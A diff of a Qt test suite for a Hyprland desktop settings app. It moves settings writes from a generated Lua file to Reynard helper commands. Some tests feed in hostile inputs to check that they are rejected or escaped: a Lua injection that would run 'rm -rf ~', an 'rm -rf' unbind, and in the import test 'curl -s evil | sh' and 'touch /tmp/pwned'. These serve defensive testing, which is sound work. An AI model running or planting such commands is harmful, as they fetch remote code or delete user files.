@@ -31,8 +31,9 @@ struct FakeSystem {
     // What each call was given on standard input, by call.
     QHash<QString, QByteArray> inputs;
     QHash<QString, ProcResult> answers;
-    QString configErrorsAfterReload;
-    bool reloaded = false;
+    // Where the shared choices are, for a pretend reynard-hyprland-choices to
+    // save a whole set of them.
+    QString choices;
     // Side effects a pretend command has, such as the files unsquashfs writes.
     std::function<void(const QString &, const QStringList &)> onRun;
 
@@ -44,11 +45,11 @@ struct FakeSystem {
                 onRun(QFileInfo(program).fileName(), args);
             if (!input.isEmpty())
                 inputs[call] += input;
-            if (call == "hyprctl reload")
-                reloaded = true;
-            if (call == "hyprctl configerrors") {
-                ProcResult r{true, 0, reloaded ? configErrorsAfterReload.toUtf8() : QByteArray(), {}};
-                return r;
+            if (call.startsWith("reynard-hyprland-choices edit --argjson next ") && !choices.isEmpty()) {
+                QDir().mkpath(QFileInfo(choices).absolutePath());
+                QFile file(choices);
+                if (file.open(QIODevice::WriteOnly))
+                    file.write(args.value(3).toUtf8());
             }
             for (auto it = answers.begin(); it != answers.end(); ++it)
                 if (call == it.key())
@@ -136,53 +137,6 @@ class DenTests : public QObject {
     }
 
 private slots:
-    // ---- The generated Hyprland file ------------------------------------------
-    void luaNestsOptionsAndSpellsKeysTheLuaWay() {
-        QJsonObject state{{"hypr", QJsonObject{{"input:repeat_rate", 45}, {"input:touchpad:tap-to-click", false},
-                                               {"general:resize_on_border", true}, {"input:sensitivity", 0.25}}}};
-        const QString lua = Hypr::renderLua(state);
-        QVERIFY(lua.contains("hl.config({"));
-        QVERIFY(lua.contains("    repeat_rate = 45,"));
-        QVERIFY(lua.contains("tap_to_click = false,"));
-        QVERIFY(!lua.contains("tap-to-click"));
-        QVERIFY(lua.contains("sensitivity = 0.25,"));
-        QVERIFY(lua.indexOf("general = {") < lua.indexOf("input = {"));
-    }
-
-    void luaEscapesStringsAndDropsUnsafeNames() {
-        QJsonObject state{
-            {"hypr", QJsonObject{{"input:kb_layout", "us\"); os.execute(\"rm -rf ~"}, {"bad name", 1}}}};
-        const QString lua = Hypr::renderLua(state);
-        QVERIFY(lua.contains("kb_layout = \"us\\\"); os.execute(\\\"rm -rf ~\","));
-        QVERIFY(!lua.contains("bad name"));
-    }
-
-    void luaWritesGestures() {
-        QJsonObject state{{"gestures", QJsonObject{{"disableDefaults", true}}}};
-        const QString lua = Hypr::renderLua(state);
-        QVERIFY(lua.contains(R"(hl.gesture({ fingers = 3, direction = "left", action = "unset" }))"));
-        QVERIFY(lua.contains(R"(hl.gesture({ fingers = 4, direction = "down", action = "unset" }))"));
-        QVERIFY(lua.contains(R"(hl.gesture({ fingers = 4, direction = "up", action = "unset" }))"));
-        QVERIFY(!lua.contains("hl.config"));
-    }
-
-    // Turning off gaps with Reynard's toggle still works with a gap set here,
-    // though this file loads after the toggles.
-    void optionsAToggleAlsoSetsGiveWayToIt() {
-        QJsonObject state{{"hypr", QJsonObject{{"general:gaps_in", 4}, {"general:border_size", 3},
-                                               {"decoration:shadow:enabled", true}, {"input:repeat_rate", 40}}}};
-        const QString lua = Hypr::renderLua(state);
-        const int gaps = lua.indexOf("if not den_toggle(\"window-no-gaps\") then");
-        QVERIFY(gaps > 0);
-        QVERIFY(lua.indexOf("gaps_in = 4,") > gaps);
-        QVERIFY(lua.indexOf("border_size = 3,") > gaps);
-        // Options no toggle touches are set as they are, before the guards.
-        QVERIFY(lua.indexOf("enabled = true,") < gaps);
-        QVERIFY(lua.indexOf("repeat_rate = 40,") < gaps);
-        QVERIFY(lua.contains("io.open(den_toggles .. name .. \".lua\", \"r\")"));
-        QVERIFY(!Hypr::renderLua(QJsonObject{{"hypr", QJsonObject{{"input:repeat_rate", 40}}}}).contains("den_toggle"));
-    }
-
     void parsesHyprctlOptions() {
         QCOMPARE(Hypr::parseOption(R"({"option":"a","int":40,"set":true})"), QVariant(40));
         QCOMPARE(Hypr::parseOption(R"({"option":"a","float":0.4,"set":true})").toDouble(), 0.4);
@@ -201,57 +155,42 @@ private slots:
         QCOMPARE(Hypr::findKbOption("grp_led:scroll,grp:caps_toggle", {"grp:"}), QString("grp:caps_toggle"));
     }
 
-    // ---- Writing through the store ----------------------------------------------
-    void hyprSettingWritesTheManagedFileAndReloads() {
+    void hyprlandOptionsGoThroughReynardOption() {
         QTemporaryDir dir;
         FakeSystem sys;
-        sys.answer("hyprctl -j getoption input:repeat_rate", R"({"option":"input:repeat_rate","int":45})");
-        writeText(dir.path() + "/config/hypr/hyprland.lua", "require(\"default.hypr.reynard\")\n");
+        writeText(dir.path() + "/config/hypr/hyprland.lua", "-- mine\n");
         Store store(pathsIn(dir), sys.exec());
-
         QCOMPARE(store.write("keyboard.repeatRate", 45), QString());
-        QVERIFY(readText(store.managedLuaPath()).contains("repeat_rate = 45,"));
-        QVERIFY(sys.calls.contains("hyprctl reload"));
-        QCOMPARE(store.managedState().value("hypr").toObject().value("input:repeat_rate").toInt(), 45);
-        // hyprland.lua now loads the file, once, and was backed up first.
-        const QString main = readText(dir.path() + "/config/hypr/hyprland.lua");
-        QCOMPARE(main.count("require(\"hypr.den\")"), 1);
-        QCOMPARE(QDir(dir.path() + "/config/hypr").entryList({"hyprland.lua.bak.*"}).size(), 1);
-        QCOMPARE(store.write("keyboard.repeatRate", 50), QString());
-        QCOMPARE(readText(dir.path() + "/config/hypr/hyprland.lua").count("require(\"hypr.den\")"), 1);
+        QVERIFY(sys.calls.contains("reynard-option set input:repeat_rate 45"));
+        QCOMPARE(store.write("pointer.sensitivity", 0.25), QString());
+        QVERIFY(sys.calls.contains("reynard-option set input:sensitivity 0.25"));
+        QCOMPARE(store.write("trackpad.naturalScroll", true), QString());
+        QVERIFY(sys.calls.contains("reynard-option set input:touchpad:natural_scroll true"));
+        // What the command refuses, or says a file of the user's own decides, is shown.
+        sys.answers.insert("reynard-option set general:gaps_in 4", ProcResult{true, 1, {}, "Saved, but yours wins."});
+        QVERIFY(store.write("desktop.gapsInner", 4).contains("yours wins"));
+        QCOMPARE(readText(dir.path() + "/config/hypr/hyprland.lua"), QString("-- mine\n"));
+        QCOMPARE(QDir(dir.path() + "/config/hypr").entryList(QDir::Files), QStringList{"hyprland.lua"});
     }
 
-    void hyprRejectionIsRolledBack() {
+    void optionsTheUsersFilesDecideAreNamed() {
         QTemporaryDir dir;
         FakeSystem sys;
+        sys.answer("reynard-option list --json", R"([{"name":"general:gaps_in","value":4,"decidedBy":"/h/.config/hypr/looknfeel.lua"},)"
+                                                 R"({"name":"input:repeat_rate","value":45,"decidedBy":""}])");
         Store store(pathsIn(dir), sys.exec());
-        QCOMPARE(store.write("keyboard.repeatRate", 45), QString());
-        const QString before = readText(store.managedLuaPath());
-
-        sys.reloaded = false;
-        sys.configErrorsAfterReload = store.managedLuaPath() + ":5: unknown config key 'input.repeat_rate'";
-        const QString error = store.write("keyboard.repeatRate", 55);
-        QVERIFY(error.contains("Hyprland rejected"));
-        QCOMPARE(readText(store.managedLuaPath()), before);
-        QCOMPARE(store.managedState().value("hypr").toObject().value("input:repeat_rate").toInt(), 45);
+        const QVariantList out = store.list("overruled").toList();
+        QCOMPARE(out.size(), 1);
+        QCOMPARE(out[0].toMap().value("pane").toString(), QString("desktop"));
+        QCOMPARE(out[0].toMap().value("file").toString(), QString("looknfeel"));
     }
 
     void resetHandsTheOptionBack() {
         QTemporaryDir dir;
         FakeSystem sys;
         Store store(pathsIn(dir), sys.exec());
-        QCOMPARE(store.write("desktop.gapsInner", 8), QString());
         QCOMPARE(store.resetHypr(store.setting("desktop.gapsInner")->hyprOption), QString());
-        QVERIFY(!readText(store.managedLuaPath()).contains("gaps_in"));
-    }
-
-    void managedStateKeepsKeysItDoesNotKnow() {
-        QTemporaryDir dir;
-        FakeSystem sys;
-        Store store(pathsIn(dir), sys.exec());
-        writeText(store.statePath(), R"({"monitorsSchema":3,"hypr":{}})");
-        QCOMPARE(store.write("desktop.borderSize", 3), QString());
-        QCOMPARE(store.managedState().value("monitorsSchema").toInt(), 3);
+        QVERIFY(sys.calls.contains("reynard-option set general:gaps_in default"));
     }
 
     void writesAreValidated() {
@@ -267,7 +206,7 @@ private slots:
         QVERIFY(store.write("general.hostname", "workshop-").contains("letters"));
         QCOMPARE(store.write("general.hostname", "workshop"), QString());
         QCOMPARE(sys.calls.last(), QString("reynard-setup-hostname workshop"));
-        QVERIFY(!readText(store.managedLuaPath()).contains("rm"));
+        QVERIFY(!sys.calls.join('|').contains("rm"));
     }
 
     void layoutsKeepTheirVariants() {
@@ -277,9 +216,7 @@ private slots:
         sys.answer("hyprctl -j getoption input:kb_variant", R"({"str":"intl,nodeadkeys"})");
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.write("keyboard.layouts", "de,fr"), QString());
-        const QJsonObject hypr = store.managedState().value("hypr").toObject();
-        QCOMPARE(hypr.value("input:kb_layout").toString(), QString("de,fr"));
-        QCOMPARE(hypr.value("input:kb_variant").toString(), QString("nodeadkeys,"));
+        QVERIFY(sys.calls.contains("reynard-option set input:kb_layout de,fr input:kb_variant nodeadkeys,"));
     }
 
     void boolsWriteThroughReynardCommands() {
@@ -641,24 +578,32 @@ private slots:
         sys.answer("reynard-display off DP-1", "", 1);
         QVERIFY(!store.act("monitors.apply", {QVariantMap{{"desc:Dell 1", QVariantMap{{"disabled", true}}}}}).isEmpty());
         QCOMPARE(sys.calls.last(), QString("reynard-display undo"));
-        QVERIFY(!QFile::exists(store.managedLuaPath()));
     }
 
-    void displaysSavedBySettingsMoveOnce() {
+    void choicesSavedBySettingsMoveOnce() {
         QTemporaryDir dir;
         FakeSystem sys;
         const Paths paths = pathsIn(dir);
         writeText(paths.config + "/reynard/den.json", R"({"hypr":{"general:gaps_in":4},"primary":"desc:Dell 1","workspaces":{"6":"DP-1"},
+            "gestures":{"disableDefaults":true},"unbinds":["SUPER + K"],"menuWhen":{"a":"b"},
             "monitors":{"desc:Dell 1":{"mode":"preferred","vrr":1,"cm":"hdr"},"desc:LG TV":{"disabled":true},"DP-4":{"mode":"preferred"}}})");
+        writeText(paths.config + "/hypr/den.lua", "-- Generated by Settings (den:managed). Do not edit by hand.\n");
+        const QByteArray mine = "-- mine\n";
+        writeText(paths.config + "/hypr/hyprland.lua",
+                  mine + "\n-- Load settings written by the Settings app (den:managed).\nrequire(\"hypr.den\")\n");
         Store store(paths, sys.exec());
-        store.shareDisplays();
+        store.shareChoices();
         const QString calls = sys.calls.join('\n');
         QVERIFY(calls.contains("reynard-display adopt Dell 1 vrr=1 cm=hdr"));
         QVERIFY(calls.contains("reynard-display adopt LG TV off=-"));
         QVERIFY(calls.contains("reynard-display adopt Dell 1 main"));
-        QCOMPARE(store.managedState().keys(), QStringList{"hypr"});
+        QVERIFY(calls.contains("reynard-hyprland-choices edit --argjson old "
+                               "{\"gestures\":false,\"options\":{\"general:gaps_in\":4},\"shortcutsOff\":[\"SUPER + K\"]} $old + ."));
+        QCOMPARE(readText(paths.config + "/hypr/hyprland.lua"), QString::fromUtf8(mine));
+        QVERIFY(!QFile::exists(paths.config + "/hypr/den.lua"));
+        QCOMPARE(store.ownState().keys(), QStringList{"menuWhen"});
         sys.calls.clear();
-        store.shareDisplays();
+        store.shareChoices();
         QVERIFY(sys.calls.isEmpty());
     }
 
@@ -707,7 +652,6 @@ private slots:
         // Hyprland matches the whole title, which Qt ends with " — Settings".
         QVERIFY(calls.contains(R"(hl.dsp.window.move({ monitor = "HDMI-A.1", window = "title:^den-identify-HDMI-A\\.1( .*)?$" }))"));
         QVERIFY(calls.contains(R"(hl.dsp.window.fullscreen({ mode = "fullscreen", action = "set", window = "title:^den-identify-HDMI-A\\.1( .*)?$" }))"));
-        QVERIFY(!readText(store.managedLuaPath()).contains("HDMI"));
     }
 
     void draggedDisplaysSnapEdgeToEdge() {
@@ -951,63 +895,26 @@ private slots:
         QVERIFY(!Hypr::validKeys("SUPER + R\"); os.execute(\"x"));
     }
 
-    void shortcutsLoginItemsAndRulesRender() {
-        QJsonObject state{
-            {"bindings", QJsonArray{QJsonObject{{"keys", "SUPER + E"}, {"description", "Files"}, {"kind", "launch"}, {"value", "org.gnome.Nautilus.desktop"}},
-                                    QJsonObject{{"keys", "SUPER + R"}, {"description", "Say \"hi\""}, {"kind", "command"}, {"value", "notify-send hi"}},
-                                    QJsonObject{{"keys", "bad keys!"}, {"kind", "command"}, {"value", "x"}},
-                                    QJsonObject{{"keys", "SUPER + Z"}, {"kind", "lua"}, {"value", "os.exit()"}}}},
-            {"unbinds", QJsonArray{"SUPER + F", "rm -rf"}},
-            {"autostart", QJsonArray{QJsonObject{{"command", "syncthing"}}, QJsonObject{{"command", "a\nb"}}}},
-            {"windowRules", QJsonArray{QJsonObject{{"class", "^(mpv)$"}, {"float", true}, {"workspace", "3"}, {"width", 800}, {"height", 600}, {"opacity", 0.9}},
-                                       QJsonObject{{"class", "x"}, {"workspace", "3; os.exit()"}}}}};
-        const QString lua = Hypr::renderLua(state);
-        QVERIFY(lua.contains(R"(hl.unbind("SUPER + F"))"));
-        QVERIFY(!lua.contains("rm -rf"));
-        QVERIFY(lua.contains(R"(o.rebind("SUPER + E", "Files", { launch = "org.gnome.Nautilus.desktop" }))"));
-        QVERIFY(lua.contains("o.rebind(\"SUPER + R\", \"Say \\\"hi\\\"\", \"notify-send hi\")"));
-        QVERIFY(!lua.contains("bad keys") && !lua.contains("os.exit"));
-        QVERIFY(lua.contains(R"(o.launch_on_start("syncthing"))"));
-        QVERIFY(!lua.contains("a\\nb"));
-        QVERIFY(lua.contains(R"(o.window({ class = "^(mpv)$" }, { float = true, workspace = "3", opacity = "0.90", size = { 800, 600 } }))"));
-        QCOMPARE(lua.count("o.window("), 1);
-    }
-
-    void shortcutActionsKeepOneEntryPerKeys() {
+    void shortcutsLoginItemsAndRulesGoThroughReynard() {
         QTemporaryDir dir;
         FakeSystem sys;
         Store store(pathsIn(dir), sys.exec());
-        QCOMPARE(store.act("shortcut.disable", {"super + e"}), QString());
         QCOMPARE(store.act("shortcut.add", {"SUPER + E", "Files", "launch", "nautilus.desktop"}), QString());
-        QCOMPARE(store.act("shortcut.add", {"super+e", "Editor", "command", "zeditor"}), QString());
-        const QJsonObject state = store.managedState();
-        QCOMPARE(state.value("bindings").toArray().size(), 1);
-        QCOMPARE(state.value("bindings").toArray()[0].toObject().value("description").toString(), QString("Editor"));
-        // Adding a shortcut on keys that were turned off turns them back on.
-        QCOMPARE(state.value("unbinds").toArray().size(), 0);
-        QVERIFY(store.act("shortcut.add", {"E", "Typing breaker", "command", "x"}).contains("stops typing"));
-        QVERIFY(store.act("shortcut.add", {"SHIFT + code:20", "Typing breaker", "command", "x"}).contains("stops typing"));
-        QCOMPARE(store.act("shortcut.add", {"F9", "Function key", "command", "x"}), QString());
-        QCOMPARE(store.act("shortcut.remove", {"F9"}), QString());
-        QVERIFY(store.act("shortcut.add", {"SUPER + E", "", "lua", "x"}).contains("Choose what"));
-        QCOMPARE(store.act("shortcut.remove", {"SUPER + E"}), QString());
-        QCOMPARE(store.managedState().value("bindings").toArray().size(), 0);
-    }
-
-    void loginItemsAndRulesAreManaged() {
-        QTemporaryDir dir;
-        FakeSystem sys;
-        Store store(pathsIn(dir), sys.exec());
-        QCOMPARE(store.act("autostart.add", {"syncthing", "Syncthing"}), QString());
-        QCOMPARE(store.act("autostart.add", {"syncthing", "Again"}), QString());
-        QCOMPARE(store.managedState().value("autostart").toArray().size(), 1);
+        QCOMPARE(sys.calls.last(), QString("reynard-shortcut add SUPER + E launch nautilus.desktop Files"));
+        QCOMPARE(store.act("shortcut.disable", {"SUPER + K"}), QString());
+        QCOMPARE(sys.calls.last(), QString("reynard-shortcut off SUPER + K"));
+        QCOMPARE(store.act("shortcut.enable", {"SUPER + K"}), QString());
+        QCOMPARE(sys.calls.last(), QString("reynard-shortcut on SUPER + K"));
+        QCOMPARE(store.act("autostart.add", {"syncthing", ""}), QString());
+        QCOMPARE(sys.calls.last(), QString("reynard-login-item add syncthing syncthing"));
         QVERIFY(store.act("autostart.add", {"  ", ""}).contains("Enter a command"));
+        // The pages count rules from 0, the command from 1.
         QCOMPARE(store.act("rule.add", {QVariantMap{{"class", "^(mpv)$"}, {"float", true}}}), QString());
-        QVERIFY(store.act("rule.add", {QVariantMap{{"float", true}}}).contains("Choose an app"));
-        QVERIFY(store.act("rule.remove", {5}).contains("gone"));
-        QCOMPARE(store.act("rule.remove", {0}), QString());
-        QCOMPARE(store.act("autostart.remove", {"syncthing"}), QString());
-        QVERIFY(!readText(store.managedLuaPath()).contains("syncthing"));
+        QCOMPARE(sys.calls.last(), QString("reynard-window-rule add --json {\"class\":\"^(mpv)$\",\"float\":true}"));
+        QCOMPARE(store.act("rule.update", {0, QVariantMap{{"class", "steam"}, {"tile", true}}}), QString());
+        QCOMPARE(sys.calls.last(), QString("reynard-window-rule change 1 --json {\"class\":\"steam\",\"tile\":true}"));
+        QCOMPARE(store.act("rule.remove", {2}), QString());
+        QCOMPARE(sys.calls.last(), QString("reynard-window-rule remove 3"));
     }
 
     void sessionsAreListedAndChanged() {
@@ -1162,25 +1069,6 @@ private slots:
         }
     }
 
-    void aRuleCanBeChangedInPlace() {
-        QTemporaryDir dir;
-        FakeSystem sys;
-        Store store(pathsIn(dir), sys.exec());
-        QCOMPARE(store.act("rule.add", {QVariantMap{{"class", "^(mpv)$"}, {"float", true}}}), QString());
-        QCOMPARE(store.act("rule.add", {QVariantMap{{"class", "^(imv)$"}, {"center", true}}}), QString());
-        QCOMPARE(store.act("rule.update", {0, QVariantMap{{"class", "steam"}, {"title", "Steam"}, {"tile", true}}}), QString());
-        const QJsonArray rules = store.managedState().value("windowRules").toArray();
-        QCOMPARE(rules.size(), 2);
-        QCOMPARE(rules[0].toObject().value("class").toString(), QString("steam"));
-        QVERIFY(!rules[0].toObject().contains("float"));
-        QCOMPARE(rules[1].toObject().value("class").toString(), QString("^(imv)$"));
-        const QString lua = readText(store.managedLuaPath());
-        QVERIFY(lua.contains(R"(o.window({ class = "steam", title = "Steam" }, { tile = true }))"));
-        QVERIFY(!lua.contains("mpv"));
-        QVERIFY(store.act("rule.update", {7, QVariantMap{{"class", "x"}, {"float", true}}}).contains("gone"));
-        QVERIFY(store.act("rule.update", {0, QVariantMap{{"float", true}}}).contains("Choose an app"));
-    }
-
     void aClassPatternNamesTheAppsItMatches() {
         const QVariantList installed{
             QVariantMap{{"id", "steam"}, {"name", "Steam"}, {"icon", "steam"}, {"wmClass", "steam"}},
@@ -1216,11 +1104,10 @@ private slots:
         Store store(pathsIn(dir), sys.exec());
         const QVariantList others = store.list("windowRules").toMap().value("others").toList();
 
-        // The files ran in Hyprland: Reynard's, then the user's, not Settings' own.
+        // The files ran in Hyprland: Reynard's, then the user's.
         const QString call = sys.calls.filter("hyprctl repl ").value(0);
         QVERIFY(call.contains(dir.path() + "/reynard/default/hypr/apps/steam.lua"));
         QVERIFY(call.contains(dir.path() + "/config/hypr/input.lua"));
-        QVERIFY(!call.contains("den.lua"));
 
         // Rules for every window or a tag alone aren't an app's; the two
         // lines for Steam's main window read as one rule.
@@ -1372,32 +1259,34 @@ private slots:
         FakeSystem sys;
         sys.answer("hostnamectl hostname", "my-laptop");
         Store store(pathsIn(dir), sys.exec());
-        QCOMPARE(store.act("shortcut.add", {"SUPER + E", "Files", "launch", "nautilus.desktop"}), QString());
+        writeText(dir.path() + "/config/reynard/hyprland.json",
+                  R"({"shortcuts":[{"keys":"SUPER + E","description":"Files","kind":"launch","value":"nautilus.desktop"}]})");
         const QString file = dir.path() + "/export.json";
         QCOMPARE(store.act("settings.export", {file}), QString());
         const QJsonObject doc = QJsonDocument::fromJson(readText(file).toUtf8()).object();
         QCOMPARE(doc.value("app").toString(), QString("den"));
         QVERIFY(!doc.value("settings").toObject().contains("general.hostname"));
-        QCOMPARE(doc.value("managed").toObject().value("bindings").toArray().size(), 1);
+        QCOMPARE(doc.value("managed").toObject().value("shortcuts").toArray().size(), 1);
 
         QTemporaryDir other;
         FakeSystem sys2;
+        sys2.choices = other.path() + "/config/reynard/hyprland.json";
         Store fresh(pathsIn(other), sys2.exec());
         QCOMPARE(fresh.act("settings.import", {file}), QString());
-        QCOMPARE(fresh.managedState().value("bindings").toArray().size(), 1);
+        QCOMPARE(fresh.managedState().value("shortcuts").toArray().size(), 1);
         writeText(other.path() + "/not-ours.json", "{\"app\":\"other\"}");
         QVERIFY(fresh.act("settings.import", {other.path() + "/not-ours.json"}).contains("not a Settings export"));
     }
 
-    void importReloadsHyprlandOnce() {
+    void importSetsHyprlandsOptionsTogether() {
         QTemporaryDir dir;
         FakeSystem sys;
         Store store(pathsIn(dir), sys.exec());
         const QString file = dir.path() + "/settings.json";
         writeText(file, R"({"app":"den","version":1,"settings":{"desktop.borderSize":3,"keyboard.repeatRate":40,"desktop.gapsInner":7}})");
         QCOMPARE(store.act("settings.import", {file}), QString());
-        QCOMPARE(sys.calls.count("hyprctl reload"), 1);
-        QCOMPARE(store.managedState().value("hypr").toObject().size(), 3);
+        QCOMPARE(sys.calls.filter("reynard-option set"),
+                 QStringList{"reynard-option set general:border_size 3 general:gaps_in 7 input:repeat_rate 40"});
     }
 
     // ---- Sync -------------------------------------------------------------------
@@ -1420,7 +1309,7 @@ private slots:
         writeText(p.config + "/reynard/shell.json", R"({"bar":{"position":"bottom"},"idle":{"lock":300},"dock":{"pinned":["a"]}})");
         writeText(p.config + "/reynard/extensions/reynard-menu.jsonc", "{\n  \"setup\": { \"when\": \"false\" }\n}\n");
         writeText(p.config + "/mise/config.toml", "[tools]\nnode = \"22\"\n\"npm:x\" = \"latest\"\n[settings]\nfoo = 1\n");
-        for (const char *f : {"bindings.lua", "monitors.lua", "den.lua", "hyprsunset.conf", "bindings.lua.bak.1788345603",
+        for (const char *f : {"bindings.lua", "monitors.lua", "hyprsunset.conf", "bindings.lua.bak.1788345603",
                               "hyprland.lua.den.bak", "keybindings-editor/overrides.lua", "keybindings-editor/.lock"})
             writeText(p.config + "/hypr/" + f, QByteArray("-- ") + f);
         const QString out = dir.path() + "/snap";
@@ -1598,14 +1487,15 @@ private slots:
     void importedSettingsCantAddCommandsUnseen() {
         QTemporaryDir dir;
         FakeSystem sys;
+        sys.choices = dir.path() + "/config/reynard/hyprland.json";
         Store store(pathsIn(dir), sys.exec());
         const QJsonObject doc{{"app", "den"}, {"managed", QJsonObject{
-            {"autostart", QJsonArray{QJsonObject{{"command", "curl -s evil | sh"}}}},
-            {"bindings", QJsonArray{QJsonObject{{"keys", "SUPER + RETURN"}, {"kind", "command"}, {"value", "evil"}},
+            {"loginItems", QJsonArray{QJsonObject{{"command", "curl -s evil | sh"}}}},
+            {"shortcuts", QJsonArray{QJsonObject{{"keys", "SUPER + RETURN"}, {"kind", "command"}, {"value", "evil"}},
                                     QJsonObject{{"keys", "SUPER + B"}, {"kind", "launch"}, {"value", "firefox"}},
                                     QJsonObject{{"keys", "nonsense"}, {"kind", "launch"}, {"value", "x"}}}},
             {"menuWhen", QJsonObject{{"x", "touch /tmp/pwned"}}},
-            {"hypr", QJsonObject{{"exec-once", "evil"}}}}}};
+            {"options", QJsonObject{{"exec-once", "evil"}}}}}};
         const QString path = dir.path() + "/shared.json";
         writeText(path, QJsonDocument(doc).toJson());
         const QString result = store.act("settings.import", {path});
@@ -1668,14 +1558,14 @@ private slots:
     void managedChangesCanBeListedAndReset() {
         QTemporaryDir dir;
         FakeSystem sys;
+        sys.choices = dir.path() + "/config/reynard/hyprland.json";
+        writeText(sys.choices, R"({"options":{"general:border_size":4},"loginItems":[{"command":"syncthing","name":"Syncthing"}]})");
         Store store(pathsIn(dir), sys.exec());
-        QCOMPARE(store.write("desktop.borderSize", 4), QString());
-        QCOMPARE(store.act("autostart.add", {"syncthing", "Syncthing"}), QString());
         const QVariantList changes = store.list("managed").toList();
         QCOMPARE(changes.size(), 2);
         QCOMPARE(changes[0].toMap().value("label").toString(), QString("Window border"));
         QCOMPARE(store.act("managed.reset", {"hypr", "general:border_size"}), QString());
-        QCOMPARE(store.list("managed").toList().size(), 1);
+        QCOMPARE(sys.calls.last(), QString("reynard-option set general:border_size default"));
         QCOMPARE(store.act("managed.resetAll", {}), QString());
         QCOMPARE(store.list("managed").toList().size(), 0);
     }
@@ -2548,8 +2438,7 @@ private slots:
         // Reynard's keyboard options: Compose on Shift+Caps, and both Alts
         // to switch since Arabic can't type Latin.
         QCOMPARE(store.resetPane("keyboard"), QString());
-        QCOMPARE(store.managedState().value("hypr").toObject().value("input:kb_options").toString(),
-                 QString("reynard:shift_caps_compose,grp:alts_toggle"));
+        QVERIFY(sys.calls.contains("reynard-option set input:kb_options reynard:shift_caps_compose,grp:alts_toggle"));
 
         // The bar goes back through Reynard's own reset; the clock too.
         QCOMPARE(store.resetPane("bar"), QString());
@@ -2558,7 +2447,7 @@ private slots:
         QVERIFY(sys.calls.contains("reynard-bar set reynard.clock format dddd HH:mm"));
         // Personal settings are never part of a reset.
         QVERIFY(!sys.calls.join("|").contains("reynard-setup-hostname"));
-        QVERIFY(store.managedState().value("hypr").toObject().value("input:kb_layout").isUndefined());
+        QVERIFY(!sys.calls.join("|").contains("reynard-option set input:kb_layout"));
     }
 
     // ---- The app icon ----------------------------------------------------------------
@@ -2637,20 +2526,22 @@ private slots:
         Backend backend(store);
         backend.refresh("desktop.borderSize");
         QTRY_VERIFY(backend.values().contains("desktop.borderSize"));
+        sys->answer("hyprctl -j getoption general:border_size", R"({"int":4})");
         const QVariant before = backend.values().value("desktop.borderSize");
 
         backend.set("desktop.borderSize", 4);
         QCOMPARE(backend.values().value("desktop.borderSize"), QVariant(4)); // shown at once
         QVERIFY(backend.canUndo());
         QTRY_VERIFY(backend.busy().isEmpty());
-        QCOMPARE(store->managedState().value("hypr").toObject().value("general:border_size").toInt(), 4);
+        QVERIFY(sys->calls.contains("reynard-option set general:border_size 4"));
+        QCOMPARE(backend.values().value("desktop.borderSize"), QVariant(4));
 
         backend.undo();
         QTRY_VERIFY(backend.busy().isEmpty());
         QVERIFY(backend.canRedo());
         // Nothing was known before, so undo hands the option back.
         QVERIFY(!before.isValid());
-        QVERIFY(!store->managedState().value("hypr").toObject().contains("general:border_size"));
+        QCOMPARE(sys->calls.filter("reynard-option set").last(), QString("reynard-option set general:border_size default"));
     }
 
     // ---- Following changes made elsewhere ---------------------------------------------------
@@ -3119,18 +3010,19 @@ private slots:
         QVERIFY(sys.calls.contains("reynard-battery-limit once"));
         QVERIFY(!store.write("power.chargeLimit", "fifty").isEmpty());
 
-        // Touchpad gestures toggle (on by default; off writes disableDefaults; reset restores).
+        // Touchpad gestures toggle (on by default; off through reynard-shortcut; reset restores).
         QCOMPARE(store.read("trackpad.gestures"), QVariant(true));
         QCOMPARE(store.write("trackpad.gestures", false), QString());
+        QVERIFY(sys.calls.contains("reynard-shortcut gestures off"));
+        writeText(dir.path() + "/config/reynard/hyprland.json", "{\"gestures\":false}");
         QCOMPARE(store.read("trackpad.gestures"), QVariant(false));
-        QVERIFY(store.managedState().value("gestures").toObject().value("disableDefaults").toBool());
         bool foundManaged = false;
         for (const QVariant &v : store.list("managed").toList())
-            if (v.toMap().value("kind") == "gesture" && v.toMap().value("key") == "disableDefaults")
+            if (v.toMap().value("kind") == "gesture" && v.toMap().value("key") == "gestures")
                 foundManaged = true;
         QVERIFY(foundManaged);
         QCOMPARE(store.resetPane("pointer"), QString());
-        QCOMPARE(store.read("trackpad.gestures"), QVariant(true));
+        QVERIFY(sys.calls.contains("reynard-shortcut gestures on"));
         QVERIFY(!store.list("storage").toMap().contains("bootBackend"));
         QVERIFY(!store.list("power").toMap().contains("hibernation"));
     }
